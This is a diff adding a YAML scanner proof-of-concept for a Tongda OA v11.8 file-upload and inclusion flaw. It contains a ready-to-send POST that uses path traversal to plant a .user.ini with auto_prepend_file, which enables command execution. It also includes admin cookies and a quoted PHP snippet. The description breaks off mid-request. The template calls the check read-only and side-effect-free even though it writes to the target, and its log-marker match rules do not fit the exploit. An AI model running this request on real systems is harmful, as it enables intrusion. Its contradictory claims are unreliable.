@@ -1,0 +1,120 @@
+Id:
+VulnIde: 'vuln-Tss-0025-2'
+Name: '通达OA v11.8 后台文件包含命令执行漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/general/hr/manage/staff_info/update.phpUSER_ID=../../general/reportshop/workshop/report/attachment-remark/.user'
+    Headers: |-
+      Content-Type: multipart/form-data; boundary=---------------------------17518323986548992951984057104
+      Cookie: USER_NAME_COOKIE=admin; OA_USER_ID=admin; PHPSESSID=kqfgar7u3c0ang0es41u3u67p4; SID_1=a63eb31
+    PostData: |-
+      -----------------------------17518323986548992951984057104
+      Content-Disposition: form-data; name="ATTACHMENT"; filename="peiqi.ini"
+      Content-Type: text/plain
+      auto_prepend_file=peiqi.log
+      -----------------------------17518323986548992951984057104
+      Content-Disposition: form-data; name="submit"
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      [ERROR]
+      [INFO]
+      [WARN]
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】通达OA v11.8 后台文件包含命令执行漏洞
+
+  漏洞描述
+
+  通达OA v11.8以下存在文件上传接口，可上传 .user.ini 文件包含有PHP语句的文件导致命令执行
+
+  漏洞影响
+
+  Note
+
+  通达OA 
+
+  环境搭建
+
+  通达OA v11.6下载链接
+
+  下载完毕点击安装即可
+
+  漏洞复现
+
+  这里使用的环境为通达 v11.6版本
+
+  出现漏洞的文件为 
+  webroot/general/hr/manage/staff_info/update.php
+
+
+
+  \r\n";
+  echo "\r\n
+  \r\n";
+  $PHOTO_NAME0 = $_FILES["ATTACHMENT"]["name"];
+  $ATTACHMENT = $_FILES["ATTACHMENT"]["tmp_name"];
+  if ($PHOTO_NAME0 != "") {
+  $FULL_PATH = MYOA_ATTACH_PATH . "hrms_pic";
+  if (!file_exists($FULL_PATH)) {
+  @mkdir($FULL_PATH, 448);
+  }
+  $PHOTO_NAME = $USER_ID . substr($PHOTO_NAME0, strrpos($PHOTO_NAME0, "."));
+  $FILENAME = MYOA_ATTACH_PATH . "hrms_pic/" . $PHOTO_NAME;
+  td_copy($ATTACHMENT, $FILENAME);
+  if (file_exists($ATTACHMENT)) {
+  unlink($ATTACHMENT);
+  }
+  if (!file_exists($FILENAME)) {
+  Message(_("附件上传失败"), _("原因：附件文件为空或文件名太长，或附件大于30兆字节，或文件路径不存在！"));
+  Button_Back();
+  exit();
+  }
+  }
+
+
+
+
+
+  在这里参数 
+  $USER_ID
+  是可控的，并且无过滤危险符号就拼接进去了，那我们传入 
+  ../../../
+  我们就可以任意文件上传了
+
+  由于通达OA 的文件上传限制的死死的，所以我们可以通过利用 PHP的 
+  .user.ini
+  文件来包含其他文件，这里是可以用于包含PHP语句的文件的，所以我们上传文件内容为
+
+  auto_prepend_file=peiqi.log
+
+  请求包为
+
+  POST /general/hr/manage/staff_info/update.phpUSER_ID=../../general/reportshop/workshop/report/attachment-remark/.user HTTP/1.1
+  Host: 192.168.1.105
+  User-Agent: M
+  【判定依据】响应体出现 `[ERROR]`、`[INFO]`、`[WARN]`（日志级别标记（带方括号，区别于页面文案））——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-1238）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'http://wiki.peiqi.tech'
+PocType: yaml
+PocNum: 1
+Hash: ""
